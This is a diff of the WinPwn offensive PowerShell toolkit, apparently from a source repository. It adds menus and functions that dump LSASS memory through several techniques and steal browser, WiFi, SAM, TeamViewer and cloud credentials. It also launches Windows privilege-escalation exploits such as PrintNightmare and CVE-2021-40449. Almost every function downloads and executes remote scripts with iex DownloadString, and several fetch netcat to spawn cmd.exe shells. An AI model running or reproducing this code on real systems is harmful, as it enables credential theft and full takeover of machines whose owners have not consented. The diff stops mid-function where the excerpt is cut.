+                1{iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/DumpWCM.ps1');Write-Host "Dumping now, output goes to .\Exploitation\WCMCredentials.txt"; Invoke-WCMDump >> $currentPath\Exploitation\WCMCredentials.txt}
                 2{if (isadmin){obfuskittiedump}}
                 3{if(isadmin){safedump}}
                 4{if(isadmin){dumplsass}}
                 5{lazagnemodule}
-                6{Write-Host -ForegroundColor Yellow 'Getting all theese Browser Creds using Sharpweb. Output goes to .\Exploitation\';iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Sharpweb.ps1'); Invoke-Sharpweb -command "all" >> $currentPath\Exploitation\Browsercredentials.txt}
-		        7{kittenz}
-		        8{if(isadmin){wificreds}}
-		        9{if(isadmin){samfile}}
-			10{SharpCloud}
-			11{decryptteamviewer}
+                6{Write-Host -ForegroundColor Yellow 'Getting all theese Browser Creds using Sharpweb. Output goes to .\Exploitation\';iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-Sharpweb.ps1'); Invoke-Sharpweb -command "all" >> $currentPath\Exploitation\Browsercredentials.txt}
+            7{kittenz}
+            8{if(isadmin){wificreds}}
+            9{if(isadmin){samfile}}
+      10{SharpCloud}
+      11{decryptteamviewer}
+      12{SCCMDumpNAA}
              }
         }
-        While ($masterquestion -ne 12)
+        While ($masterquestion -ne 13)
 }
+
+
+function lsassdumps
+{
+        do
+        {
+       @'
+             
+__        ___       ____                 
+\ \      / (_)_ __ |  _ \__      ___ __  
+ \ \ /\ / /| | '_ \| |_) \ \ /\ / | '_ \ 
+  \ V  V / | | | | |  __/ \ V  V /| | | |
+   \_/\_/  |_|_| |_|_|     \_/\_/ |_| |_|
+   --> Dump lsass for sweet creds
+'@
+            Write-Host "================ WinPwn ================"
+            Write-Host -ForegroundColor Green '1. Use HandleKatz! '
+            Write-Host -ForegroundColor Green '2. Use WerDump! '
+            Write-Host -ForegroundColor Green '3. Dump lsass using rundll32 technique!'
+            Write-Host -ForegroundColor Green '4. Dump lsass using NanoDump!'
+            Write-Host -ForegroundColor Green '5. Go back '
+            Write-Host "================ WinPwn ================"
+            $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
+            
+            Switch ($masterquestion) 
+            {
+                1{if(isadmin){HandleKatz}else{Write-Host -ForegroundColor Red "You need to use an elevated process (lokal Admin)"}}
+                2{if(isadmin){werDump}else{Write-Host -ForegroundColor Red "You need to use an elevated process (lokal Admin)"}}
+                3{if(isadmin){Dumplsass}else{Write-Host -ForegroundColor Red "You need to use an elevated process (lokal Admin)"}}
+                4{if(isadmin){NanoDumpChoose}else{Write-Host -ForegroundColor Red "You need to use an elevated process (lokal Admin)"}}
+             }
+        }
+        While ($masterquestion -ne 5)
+
+}
+
+function NanoDumpChoose
+{
+        do
+        {
+       @'
+             
+__        ___       ____                 
+\ \      / (_)_ __ |  _ \__      ___ __  
+ \ \ /\ / /| | '_ \| |_) \ \ /\ / | '_ \ 
+  \ V  V / | | | | |  __/ \ V  V /| | | |
+   \_/\_/  |_|_| |_|_|     \_/\_/ |_| |_|
+   --> NanoDump Submenu
+'@
+            Write-Host "================ WinPwn ================"
+            Write-Host -ForegroundColor Green '1. Dump LSASS with a valid signature! '
+            Write-Host -ForegroundColor Green '2. Dump LSASS with an invalid signature, has to be restored afterwards (see NanoDump README)! '
+            Write-Host -ForegroundColor Green '3. Go back '
+            Write-Host "================ WinPwn ================"
+            $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
+            
+            Switch ($masterquestion) 
+            {
+                1{if(isadmin){NanoDump -valid}}
+                2{if(isadmin){NanoDump}}
+            }
+        }
+        While ($masterquestion -ne 3)
+
+}
+
+function NanoDump
+{
+<#
+    .DESCRIPTION
+        Execute NanoDump Shellcode to dump lsass.
+        Main Credits to https://github.com/helpsystems/nanodump
+        Author: Fabian Mosch, Twitter: @ShitSecure
+    #>
+
+Param
+    (
+        [switch]
+        $valid
+)
+
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-NanoDump.ps1')
+
+    if ($valid)
+    {
+        Invoke-NanoDump -valid
+    }
+    else
+    {
+        Invoke-NanoDump
+    }
+}
+
+function werDump
+{
+  <#
+        .DESCRIPTION
+        Dump lsass via wer, credit goes to https://twitter.com/JohnLaTwC/status/1411345380407578624
+        Author: @S3cur3Th1sSh1t
+    #>
+    Write-Host "Dumping to C:\windows\temp\dump.txt"
+    $WER = [PSObject].Assembly.GetType('System.Management.Automation.WindowsErrorReporting');$WERNativeMethods = $WER.GetNestedType('NativeMethods', 'NonPublic');$Flags = [Reflection.BindingFlags] 'NonPublic, Static';$MiniDumpWriteDump = $WERNativeMethods.GetMethod('MiniDumpWriteDump', $Flags);$ProcessDumpPath = 'C:\windows\temp\dump.txt';$FileStream = New-Object IO.FileStream($ProcessDumpPath, [IO.FileMode]::Create);$p=Get-Process lsass;$Result = $MiniDumpWriteDump.Invoke($null, @($p.Handle,$p.Id,$FileStream.SafeFileHandle,[UInt32] 2,[IntPtr]::Zero,[IntPtr]::Zero,[IntPtr]::Zero));$FileStream.Close()
+    if (test-Path "C:\windows\temp\dump.txt")
+    {
+        Write-Host "Lsass dump success: " $Result
+    }
+
+}
+
+function HandleKatz
+{
+  <#
+        .DESCRIPTION
+        Dump lsass, credit goes to https://github.com/codewhitesec/HandleKatz, @thefLinkk
+        Author: @S3cur3Th1sSh1t
+    #>
+     param(
+        [switch]
+        $noninteractive,
+        [Switch]
+        $consoleoutput
+        )
+    if(!$consoleoutput){pathcheck}
+    $currentPath = (Get-Item -Path ".\" -Verbose).FullName
+    if (isadmin)
+    {
+      $processes = Get-Process
+      $dumpid = foreach ($process in $processes){if ($process.ProcessName -eq "lsass"){$process.id}}
+      
+      iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Invoke-Handlekatz.ps1')
+      
+      Write-Host "Trying to dump the ID: $dumpid"
+      Sleep 2
+
+      Invoke-HandleKatz -handProcID $dumpid
+      
+      Write-Host "The dump via HandleKatz is obfuscated to avoid lsass dump detections on disk. To decode it you can/should use the following: https://github.com/codewhitesec/HandleKatz/blob/main/Decoder.py"
+    }
+    else{Write-Host "No Admin rights, start again using a privileged session!"}
+}
+
 function Decryptteamviewer
 {
- param(
+  param(
         [switch]
         $noninteractive,
         [Switch]
@@ -596,7 +758,7 @@ function Decryptteamviewer
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if(!$consoleoutput){pathcheck}
     # Wrote this Script myself, credit goes to @whynotsecurity - https://whynotsecurity.com/blog/teamviewer/
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/TeamViewerDecrypt/master/TeamViewerDecrypt.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/TeamViewerDecrypt/master/TeamViewerDecrypt.ps1')
     if(!$consoleoutput){
         TeamviewerDecrypt >> $currentPath\Exploitation\TeamViewerPasswords.txt
         Get-Content $currentPath\Exploitation\TeamViewerPasswords.txt
@@ -608,7 +770,7 @@ function Decryptteamviewer
 }
 function SharpCloud
 {
- param(
+  param(
         [switch]
         $noninteractive,
         [Switch]
@@ -616,7 +778,7 @@ function SharpCloud
         )
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if(!$consoleoutput){pathcheck}
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpCloud.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpCloud.ps1')
     if(!$consoleoutput){
         Invoke-SharpCloud -Command all >> $currentPath\Exploitation\CloudCreds.txt
         Get-Content $currentPath\Exploitation\CloudCreds.txt
@@ -627,7 +789,7 @@ function SharpCloud
 
 function Safedump
 {
- param(
+  param(
         [switch]
         $noninteractive,
         [Switch]
@@ -635,14 +797,22 @@ function Safedump
         )
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if(!$consoleoutput){pathcheck}
-    blocketw
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Invoke-Sharpcradle/master/Invoke-Sharpcradle.ps1')
-    Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/blob/master/Ghostpack/SafetyKatz.exe?raw=true
+    
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Invoke-Sharpcradle/master/Invoke-Sharpcradle.ps1')
+    
+	if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+	{
+		Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/blob/master/Ghostpack/SafetyKatz.exe?raw=true
+	}
+	else
+	{
+		Invoke-Sharpcradle -uri $S3cur3Th1sSh1t_repo/Creds/master/Ghostpack/SafetyKatz.exe
+	}
 }
     
 function Obfuskittiedump
 {
- param(
+  param(
         [switch]
         $noninteractive,
         [Switch]
@@ -650,7 +820,7 @@ function Obfuskittiedump
         )
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if(!$consoleoutput){pathcheck}
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/mimi.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/mimi.ps1')
     Write-Host -ForegroundColor Yellow "Dumping Credentials output goes to .\Exploitation\Credentials.txt"
     if(!$consoleoutput){
         Invoke-TheKatz >> $currentPath\Exploitation\Credentials.txt
@@ -660,7 +830,7 @@ function Obfuskittiedump
 }
 function Wificreds
 {
- param(
+  param(
         [switch]
         $noninteractive,
         [Switch]
@@ -668,7 +838,7 @@ function Wificreds
         )
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if(!$consoleoutput){pathcheck}
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Get-WLAN-Keys.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Get-WLAN-Keys.ps1')
     Write-Host "Saving to .\Exploitation\WIFI_Keys.txt"
     if(!$consoleoutput){
         Get-WLAN-Keys >> $currentPath\Exploitation\WIFI_Keys.txt
@@ -679,7 +849,7 @@ function Wificreds
     
 function Kittenz
 {
- param(
+  param(
         [switch]
         $noninteractive,
         [Switch]
@@ -687,7 +857,7 @@ function Kittenz
         )
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if(!$consoleoutput){pathcheck}
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/obfuskittie.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/obfuskittie.ps1')
     Write-Host -ForegroundColor Yellow 'Running the small kittie, output to .\Exploitation\kittenz.txt'
     if(!$consoleoutput){
         inbox | out-string -Width 5000 >> $currentPath\Exploitation\kittenz.txt
@@ -698,7 +868,7 @@ function Kittenz
     
 function Samfile
 {
- param(
+  param(
         [switch]
         $noninteractive,
         [Switch]
@@ -706,7 +876,7 @@ function Samfile
         )
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if(!$consoleoutput){pathcheck}
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Invoke-PowerDump.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Invoke-PowerDump.ps1')
     Write-Host "Dumping SAM, output to .\Exploitation\SAMDump.txt"
     if(!$consoleoutput){
         Invoke-PowerDump >> $currentPath\Exploitation\SAMDump.txt
@@ -717,7 +887,7 @@ function Samfile
 
 function Dumplsass
 {
-<#
+  <#
         .DESCRIPTION
         Dump lsass, credit goes to https://modexp.wordpress.com/2019/08/30/minidumpwritedump-via-com-services-dll/
         Author: @S3cur3Th1sSh1t
@@ -733,40 +903,40 @@ function Dumplsass
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if (isadmin)
     {
-    	try{
-    	$processes = Get-Process
-    	$dumpid = foreach ($process in $processes){if ($process.ProcessName -eq "lsass"){$process.id}}
-	    Write-Host "Found lsass process with ID $dumpid - starting dump with rundll32"
-	    if(!$consoleoutput){
-            Write-Host "Dumpfile goes to .\Exploitation\$env:computername.dmp "
-	        rundll32 C:\Windows\System32\comsvcs.dll, MiniDump $dumpid $currentPath\Exploitation\$env:computername.dmp full
+      try{
+      $processes = Get-Process
+      $dumpid = foreach ($process in $processes){if ($process.ProcessName -eq "lsass"){$process.id}}
+      Write-Host "Found lsass process with ID $dumpid - starting dump with rundll32"
+      if(!$consoleoutput){
+            Write-Host "Dumpfile goes to .\Exploitation\$env:computername.log "
+          rundll32 C:\Windows\System32\comsvcs.dll, MiniDump $dumpid $currentPath\Exploitation\$env:computername.log full
         }
         else{
-            Write-Host "Dumpfile goes to C:\windows\temp\$env:computername.dmp "
-            rundll32 C:\Windows\System32\comsvcs.dll, MiniDump $dumpid C:\windows\temp\$env:computername.dmp full
+            Write-Host "Dumpfile goes to C:\windows\temp\$env:computername.log "
+            rundll32 C:\Windows\System32\comsvcs.dll, MiniDump $dumpid C:\windows\temp\$env:computername.log full
         }
-	}
-	catch{
-		Write-Host "Something went wrong, using safetykatz instead"
-                 iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/SafetyDump.ps1')
+    }
+    catch{
+      Write-Host "Something went wrong, using safetykatz instead"
+                 iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/SafetyDump.ps1')
                  if(!$consoleoutput){
                     Write-Host -ForegroundColor Yellow 'Dumping lsass to .\Exploitation\debug.bin :'
                     Safetydump
-		            move C:\windows\temp\debug.bin $currentPath\Exploitation\debug.bin
+                move C:\windows\temp\debug.bin $currentPath\Exploitation\debug.bin
                 }
                 else
                 {
                     Write-Host -ForegroundColor Yellow 'Dumping lsass to C:\windows\temp\debug.bin :'
                     Safetydump
                 }
-	    }
+      }
     }
     else{Write-Host "No Admin rights, start again using a privileged session!"}
 }
 
 function Kernelexploits
 {
-<#
+  <#
         .DESCRIPTION
         Get a SYSTEM Shell using Kernel exploits. Most binaries are the original poc exploits loaded via Invoke-Refl3ctiv3Pe!njection + obfuscated afterwards for @msi bypass
         Author: @S3cur3Th1sSh1t
@@ -791,67 +961,84 @@ __        ___       ____
     do
     {
         Write-Host "================ WinPwn ================"
- 	    Write-Host -ForegroundColor Green '1. MS15-077 - (XP/Vista/Win7/Win8/2000/2003/2008/2012) x86 only!'
- 	    Write-Host -ForegroundColor Green '2. MS16-032 - (2008/7/8/10/2012)!'
+      Write-Host -ForegroundColor Green '1. MS15-077 - (XP/Vista/Win7/Win8/2000/2003/2008/2012) x86 only!'
+      Write-Host -ForegroundColor Green '2. MS16-032 - (2008/7/8/10/2012)!'
         Write-Host -ForegroundColor Green '3. MS16-135 - (WS2k16 only)! '
         Write-Host -ForegroundColor Green '4. CVE-2018-8120 - May 2018, Windows 7 SP1/2008 SP2,2008 R2 SP1! '
         Write-Host -ForegroundColor Green '5. CVE-2019-0841 - April 2019!'
         Write-Host -ForegroundColor Green '6. CVE-2019-1069 - Polarbear Hardlink, Credentials needed - June 2019! '
         Write-Host -ForegroundColor Green '7. CVE-2019-1129/1130 - Race Condition, multiples cores needed - July 2019! '
-	    Write-Host -ForegroundColor Green '8. CVE-2019-1215 - September 2019 - x64 only! '
-	    Write-Host -ForegroundColor Green '9. CVE-2020-0683 - February 2020 - x64 only! '
+      Write-Host -ForegroundColor Green '8. CVE-2019-1215 - September 2019 - x64 only! '
+      Write-Host -ForegroundColor Green '9. CVE-2020-0683 - February 2020 - x64 only! '
         Write-Host -ForegroundColor Green '10. CVE-2020-0796 - March 2020 - SMBGhost only SMBV3 with compression - no bind shell! '
-	Write-Host -ForegroundColor Green '11. CVE-2020-0787 - March 2020 - all windows versions - BITSArbitraryFileMove ! '
-        Write-Host -ForegroundColor Green '12. Juicy-Potato Exploit from SeImpersonate or SeAssignPrimaryToken to SYSTEM!'
-        Write-Host -ForegroundColor Green '13. PrintSpoofer - Abusing Impersonation Privileges on Windows 10 and Server 2019!'
-        Write-Host -ForegroundColor Green '14. Exit. '
+      Write-Host -ForegroundColor Green '11. CVE-2020-0787 - March 2020 - all windows versions - BITSArbitraryFileMove ! '
+        Write-Host -ForegroundColor Green '12. PrintNightmare - CVE-2021-34527/CVE-2021-1675 - June 2021 - All Windows versions running the Spooler Service!'
+        Write-Host -ForegroundColor Green '13. CallbackHell - CVE-2021-40449 - October 2021 - Win7, Win8, Win10 (some builts), Server 2008/R2, Server 2012/R2, Server 2016/2019(some builts) - https://github.com/ly4k/CallbackHell - Pop CMD default shellcode!'
+        Write-Host -ForegroundColor Green '14. Juicy-Potato Exploit from SeImpersonate or SeAssignPrimaryToken to SYSTEM!'
+        Write-Host -ForegroundColor Green '15. PrintSpoofer - Abusing Impersonation Privileges on Windows 10 and Server 2019!'
+        Write-Host -ForegroundColor Green '16. Go back '
         Write-Host "================ WinPwn ================"
         $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
 
         Switch ($masterquestion) 
         {
-	        1{ms15-077}
-            2{ms16-32}
-            3{ms16-135}
-            4{CVE-2018-8120}
-            5{CVE-2019-0841}
-            6{cve-2019-1069}
-            7{CVE-2019-1129}
-	        8{CVE-2019-1215}
-	        9{CVE-2020-0683-lpe}
-            10{cve-2020-0796}
-            11{cve-2020-0787-lpe}
-	    12{juicypot}
-            13{printspoofer}
-       }
+          1{ms15-077}
+          2{ms16-32}
+          3{ms16-135}
+          4{CVE-2018-8120}
+          5{CVE-2019-0841}
+          6{cve-2019-1069}
+          7{CVE-2019-1129}
+          8{CVE-2019-1215}
+          9{CVE-2020-0683-lpe}
+          10{cve-2020-0796}
+          11{cve-2020-0787-lpe}
+          12{PrintNightmare}
+          13{CVE-2021-40449-exp}
+          14{juicypot}
+            15{printspoofer}
+        }
     }
- While ($masterquestion -ne 14)
+    While ($masterquestion -ne 16)
 
 }
 
 function testtemp
 {
- if(!(Test-Path -Path C:\temp\))
- {
+  if(!(Test-Path -Path C:\temp\))
+  {
     mkdir C:\temp
- }
+  }
+}
+
+function PrintNightmare
+{
+    $DriverName = -join ((65..90) + (97..122) | Get-Random -Count 8 | % {[char]$_})
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Invoke-PrintNightmare.ps1')
+    Invoke-Nightmare -DriverName $DriverName
+}
+
+function CVE-2021-40449-exp
+{
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/CVE-2021-40449.ps1')
+    CVE-2021-40449
 }
 
 function cve-2020-0796
 {
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/cve-2020-0796-lpe.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/cve-2020-0796-lpe.ps1')
     cve-2020-0796-lpe
 }
 
 function cve-2020-0787-lpe
 {
-	iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/cve-2020-0787.ps1')
-	cve-2020-0787
+  iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/cve-2020-0787.ps1')
+  cve-2020-0787
 }
 
 function printspoofer
 {
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/printspoof_interactive.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/printspoof_interactive.ps1')
     printspoof
 }
 
@@ -859,8 +1046,8 @@ function CVE-2020-0683-lpe
 {
     if ([Environment]::Is64BitProcess)
     {
-        iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/cve-2020-0683.ps1')
-    	CVE-2020-0683
+        iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/cve-2020-0683.ps1')
+      CVE-2020-0683
     }
     else
     {
@@ -871,11 +1058,18 @@ function CVE-2020-0683-lpe
 function CVE-2019-1215
 {
     testtemp
-    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-    Invoke-Webrequest -Uri "https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe" -Outfile C:\temp\nc.exe
+    
+    if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+	{
+		Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe' -Outfile C:\temp\nc.exe
+	}
+	else
+	{
+		Invoke-WebRequest -Uri ($S3cur3Th1sSh1t_repo + '/Creds/master/exeFiles/winexploits/nc.exe') -Outfile C:\temp\nc.exe
+	}
     if ([Environment]::Is64BitProcess)
     {
-        iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/cve-2019-1215.ps1')
+        iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/cve-2019-1215.ps1')
     }
     else
     {
@@ -887,36 +1081,49 @@ function CVE-2019-1215
 function ms15-077
 {
     testtemp
-    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-    Invoke-Webrequest -Uri "https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe" -Outfile C:\temp\nc.exe
+    
+    if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+	{
+		Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe' -Outfile C:\temp\nc.exe
+	}
+	else
+	{
+		Invoke-WebRequest -Uri ($S3cur3Th1sSh1t_repo + '/Creds/master/exeFiles/winexploits/nc.exe') -Outfile C:\temp\nc.exe
+	}
     if ([Environment]::Is64BitProcess)
     {
         Write-Host "Only x86, Sorry"
-	Start-Sleep -Seconds 3
+    Start-Sleep -Seconds 3
     }
     else
     {
-        iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/m15-077.ps1')
-	MS15-077 -command "C:\temp\nc.exe 127.0.0.1 4444"
-	Start-Sleep -Seconds 3
-	cmd /c start powershell -Command {C:\temp\nc.exe 127.0.0.1 4444}
+        iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/m15-077.ps1')
+    MS15-077 -command "C:\temp\nc.exe 127.0.0.1 4444"
+    Start-Sleep -Seconds 3
+    cmd /c start powershell -Command {C:\temp\nc.exe 127.0.0.1 4444}
     }
     
 
 }
 function Juicypot
 {
-    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
     testtemp
-    Invoke-Webrequest -Uri "https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe" -Outfile C:\temp\nc.exe
+    if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+	{
+		Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe' -Outfile C:\temp\nc.exe
+	}
+	else
+	{
+		Invoke-WebRequest -Uri ($S3cur3Th1sSh1t_repo + '/Creds/master/exeFiles/winexploits/nc.exe') -Outfile C:\temp\nc.exe
+	}
     if ([Environment]::Is64BitProcess)
     {
-        iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/juicypotato64.ps1')
+        iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/juicypotato64.ps1')
         Invoke-JuicyPotato -Command "C:\temp\nc.exe 127.0.0.1 4444 -e cmd.exe"
     }
     else
     {
-        iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/invoke-juicypotato.ps1')
+        iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/invoke-juicypotato.ps1')
         Invoke-JuicyPotato -Command "C:\temp\nc.exe 127.0.0.1 4444 -e cmd.exe"
     }
     Start-Sleep -Seconds 3
@@ -926,9 +1133,15 @@ function Juicypot
 function CVE-2018-8120
 {
     testtemp
-    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-    Invoke-Webrequest -Uri "https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe" -Outfile C:\temp\nc.exe
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/cve-2018-8120.ps1')
+    if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+	{
+		Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe' -Outfile C:\temp\nc.exe
+	}
+	else
+	{
+		Invoke-WebRequest -Uri ($S3cur3Th1sSh1t_repo + '/Creds/master/exeFiles/winexploits/nc.exe') -Outfile C:\temp\nc.exe
+	}
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/cve-2018-8120.ps1')
     cve-2018-8120 -command "C:\temp\nc.exe 127.0.0.1 4444"
     Start-Sleep -Seconds 3
     cmd /c start powershell -Command {C:\temp\nc.exe 127.0.0.1 4444}
@@ -937,73 +1150,123 @@ function CVE-2018-8120
 function CVE-2019-0841
 {
     testtemp
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/SecureThisShit/Invoke-Sharpcradle/master/Invoke-Sharpcradle.ps1')
-    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-    Invoke-Webrequest -Uri "https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe" -Outfile C:\temp\nc.exe
-    Invoke-Sharpcradle -uri "https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/privesc.exe" -argument1 license.rtf
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Invoke-Sharpcradle/master/Invoke-Sharpcradle.ps1')
+    
+    if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+	{
+		Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/nc.exe' -Outfile C:\temp\nc.exe
+		Invoke-Sharpcradle -uri "https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/privesc.exe" -argument1 license.rtf
+	
+	}
+	else
+	{
+		Invoke-WebRequest -Uri ($S3cur3Th1sSh1t_repo + '/Creds/master/exeFiles/winexploits/nc.exe') -Outfile C:\temp\nc.exe
+		Invoke-Sharpcradle -uri $S3cur3Th1sSh1t_repo + "/Creds/master/exeFiles/winexploits/privesc.exe" -argument1 license.rtf
+	}
     Start-Sleep -Seconds 3
     cmd /c start powershell -Command {C:\temp\nc.exe 127.0.0.1 2000}
 }
 function CVE-2019-1129
 {
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/SecureThisShit/Invoke-Sharpcradle/master/Invoke-Sharpcradle.ps1')
-    Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpByeBear.exe -argument1 "license.rtf 2"
+	iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Invoke-Sharpcradle/master/Invoke-Sharpcradle.ps1')
+	if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+	{
+		Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpByebear.exe -argument1 "license.rtf 2"
+	}
+	else
+	{
+		Invoke-Sharpcradle -uri $S3cur3Th1sSh1t_repo/Creds/raw/master/exeFiles/winexploits/SharpByebear.exe -argument1 "license.rtf 2"
+	}
 	Write-Host -ForegroundColor Yellow 'Click into the search bar on your lower left side'
 	Start-Sleep -Seconds 15
 	Write-Host 'Next Try..'
-	Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpByeBear.exe -argument1 "license.rtf 2"
+	if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+	{
+		Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpByebear.exe -argument1 "license.rtf 2"
+	}
+	else
+	{
